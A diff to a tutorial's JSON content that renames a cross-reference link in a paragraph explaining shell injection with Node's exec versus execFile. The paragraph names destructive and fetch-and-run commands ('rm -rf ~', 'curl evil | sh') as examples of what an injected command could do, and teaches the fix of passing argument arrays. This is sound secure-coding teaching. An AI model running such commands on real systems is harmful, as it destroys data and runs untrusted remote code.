@@ -887,7 +887,7 @@
   },
   {
    "t": "p",
-   "text": "With `exec`, the \"file name\" was shell code: `/bin/sh` saw a `;`, ran `wc`, then ran the attacker's command. Replace `echo INJECTED` with `rm -rf ~` or `curl evil | sh` and you see the stakes. With `execFile`, the whole string was one argument to `wc`, which simply found no such file. This is **shell injection**, the same bug as `subprocess.run(..., shell=True)` in [Python files and pipelines](#py-files), and the rule is the same: pass an argument array and never build a command string from data.",
+   "text": "With `exec`, the \"file name\" was shell code: `/bin/sh` saw a `;`, ran `wc`, then ran the attacker's command. Replace `echo INJECTED` with `rm -rf ~` or `curl evil | sh` and you see the stakes. With `execFile`, the whole string was one argument to `wc`, which simply found no such file. This is **shell injection**, the same bug as `subprocess.run(..., shell=True)` in [Files and Regular Expressions](#py-files), and the rule is the same: pass an argument array and never build a command string from data.",
    "line": 924
   },
   {
